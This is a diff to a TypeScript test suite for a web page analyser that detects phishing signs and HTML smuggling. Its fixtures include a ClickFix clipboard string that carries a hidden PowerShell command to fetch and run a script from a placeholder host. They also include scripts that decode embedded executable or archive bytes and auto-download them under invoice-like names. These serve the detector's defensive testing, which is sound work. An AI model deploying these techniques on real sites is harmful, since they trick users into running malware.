@@ -9,6 +9,19 @@ const j = (...parts: string[]) => parts.join("");
 const SHELL = j("power", "shell");
 const CLICKFIX_SCRIPT = j("navigator.clipboard.", "writeText(", `"${SHELL} -w hidden -c i`, "ex(i", 'wr http://x.example/a.ps1)")');
 const OBFUSCATED_SCRIPT = j("ev", "al(", "at", "ob(", `"${"A".repeat(4000)}"));`);
+const SMUGGLING_SCRIPT = j(
+  `var d = at`, `ob("${j("TV", "qQ").repeat(600)}"); var b = new Uint8Array(d.length);`,
+  `for (var i = 0; i < d.length; i++) b[i] = d.charCodeAt(i);`,
+  `var u = URL.createObject`, `URL(new Bl`, `ob([b], {type: "application/octet-stream"}));`,
+  `var a = document.createElement("a"); a.href = u; a.down`, `load = "Invoice_2291.i`, `so"; a.click();`
+);
+// Base64 openings of a Windows program and a zip archive.
+const MZ = j("TVq", "QAAMAAAAEAAAA");
+const PK = j("UEs", "DBAoAAAAAAA==");
+// Ordinary "export to CSV" code: builds a blob and downloads it, but from data the page already has.
+const CSV_EXPORT_SCRIPT = `const csv = rows.map(r => r.join(",")).join("\\n"); const url = URL.createObjectURL(new Blob([csv], { type: "text/csv" }));
+  const a = document.createElement("a"); a.href = url; a.download = "orders.csv"; a.click();`;
+
 const ids = (html: string, url = "https://evil-login.example/") => analyzePage(html, new URL(url)).signals.map(s => s.id);
 
 const FAKE_BRAND_LOGIN = `<!doctype html><html><head><title>Log in to your PayPal account</title></head>
@@ -99,6 +112,74 @@ describe("analyzePage", () => {
     const got = ids(`<script>${OBFUSCATED_SCRIPT} document.addEventListener("keydown",e=>{if(e.keyCode==123){e.preventDefault()}});
       document.addEventListener("contextmenu", e => e.preventDefault()); setInterval(function(){debugger},100)</script>`);
     expect(got).toEqual(expect.arrayContaining(["page.obfuscated_script", "page.anti_analysis"]));
+  });
+
+  it("detects HTML smuggling in scripts", () => {
+    const page = analyzePage(`<p>Your document is downloading…</p><script>${SMUGGLING_SCRIPT}</script>`, new URL("https://evil-login.example/"));
+    const smuggling = page.signals.find(s => s.id === "page.html_smuggling");
+    expect(smuggling?.severity).toBe("high");
+    expect(smuggling?.evidence).toEqual(["file name: Invoice_2291.iso"]);
+  });
+
+  it("detects programs and archives embedded as data: downloads", () => {
+    const zip = `<a download="Statement.zip" href="data:application/zip;base64,${PK}">Download</a>`;
+    const exe = `<a download href="data:application/x-msdownload;base64,${MZ}">Get it</a>`;
+    expect(ids(zip)).toContain("page.html_smuggling");
+    expect(ids(exe)).toContain("page.html_smuggling");
+    const evidence = (html: string) => analyzePage(html, new URL("https://evil-login.example/")).signals.find(s => s.id === "page.html_smuggling")?.evidence;
+    expect(evidence(`<a download="Invoice.pdf" href="data:application/x-msdownload;base64,${MZ}">Invoice</a>`))
+      .toEqual(["file: Invoice.pdf, application/x-msdownload, starts like a Windows program"]);
+  });
+
+  it("reads the first bytes of an embedded download, whatever it claims to be", () => {
+    const disguised = analyzePage(`<a download="Invoice.pdf" href="data:application/pdf;base64,${MZ}">Invoice</a>`, new URL("https://evil-login.example/"));
+    expect(disguised.signals.find(s => s.id === "page.html_smuggling")?.evidence).toEqual(["file: Invoice.pdf, application/pdf, starts like a Windows program"]);
+    expect(ids(`<a download="scan.png" href="data:image/png;base64,${PK}">Scan</a>`)).toContain("page.html_smuggling");
+  });
+
+  it("treats generic binary downloads as risky only with no name or a risky one", () => {
+    expect(ids(`<a download href="data:application/octet-stream;base64,AAAA">Get</a>`)).toContain("page.html_smuggling");
+    expect(ids(`<a download="Update.iso" href="data:application/octet-stream;base64,AAAA">Get</a>`)).toContain("page.html_smuggling");
+    for (const name of ["report.csv", "notes.txt", "export.json"]) {
+      expect(ids(`<a download="${name}" href="data:application/octet-stream;base64,AAAA">Get</a>`), name).toEqual([]);
+    }
+    expect(ids(`<a download="bookmarklet.js" href="data:text/javascript,alert(1)">Get</a>`)).toEqual([]);
+  });
+
+  it("does not mistake a web app's own zip download for smuggling", () => {
+    const zipFeature = j(
+      `const token = JSON.parse(at`, `ob(jwt.split(".")[1]));`,
+      `zip.generateAsync({ type: "blob" }).then(content => { const url = URL.createObjectURL(new Blob([content]));`,
+      `const a = document.createElement("a"); a.href = url; a.down`, `load = "photos.zip"; a.click(); });`
+    );
+    expect(ids(`<button>Download all</button><script>${zipFeature}</script>`, "https://photos.example/album")).toEqual([]);
+    // An inline image as a base64 string is not a hidden file when nothing decodes it.
+    const withInlineImage = j(
+      `const placeholder = "${"iVBORw0KGgo".repeat(300)}";`,
+      `zip.generateAsync({ type: "blob" }).then(content => { const url = URL.createObjectURL(new Blob([content]));`,
+      `const a = document.createElement("a"); a.href = url; a.down`, `load = "photos.zip"; a.click(); });`
+    );
+    expect(ids(`<script>${withInlineImage}</script>`, "https://photos.example/album")).toEqual([]);
+  });
+
+  it("does not take a JSON data block for a payload", () => {
+    const state = `<script type="application/json" id="__STATE__">{"avatar":"${"QUJD".repeat(800)}"}</script>`;
+    const download = j(`const t = at`, `ob(token); const url = URL.createObject`, `URL(new Bl`, `ob([zipped]));`, `a.href = url; a.down`, `load = "photos.zip"; a.click();`);
+    expect(ids(`${state}<script>${download}</script>`, "https://photos.example/album")).toEqual([]);
+  });
+
+  it("detects smuggling whose payload waits in a text block or whose name is set far away", () => {
+    const decode = j(`var d = at`, `ob(document.getElementById("p").textContent); var b = new Uint8Array(d.length);`, `for (var i = 0; i < d.length; i++) b[i] = d.charCodeAt(i);`);
+    const save = j(`var a = document.createElement("a"); a.href = URL.createObject`, `URL(new Bl`, `ob([b])); a.down`, `load = name; a.click();`);
+    const textBlock = `<script type="text/plain" id="p">${MZ.repeat(200)}</script><script>var name = "Scan_0412.i` + `so"; ${decode} ${save}</script>`;
+    expect(ids(textBlock)).toContain("page.html_smuggling");
+    const farName = `<script>var name = "Payroll.i` + `mg"; ${"/* setup */\n".repeat(200)} var d = at` + `ob("${MZ.repeat(200)}"); ${decode.slice(decode.indexOf("var b"))} ${save}</script>`;
+    expect(ids(farName)).toContain("page.html_smuggling");
+  });
+
+  it("does not mistake ordinary file exports for smuggling", () => {
+    expect(ids(`<button>Export</button><script>${CSV_EXPORT_SCRIPT}</script>`, "https://shop.example/orders")).toEqual([]);
+    expect(ids(`<a download="report.csv" href="data:text/csv;charset=utf-8,a%2Cb">CSV</a><a download="logo.png" href="data:image/png;base64,iVBORw0KGgo=">Logo</a>`)).toEqual([]);
   });
 
   it("detects cross-domain meta refresh, hidden iframes and executable links", () => {
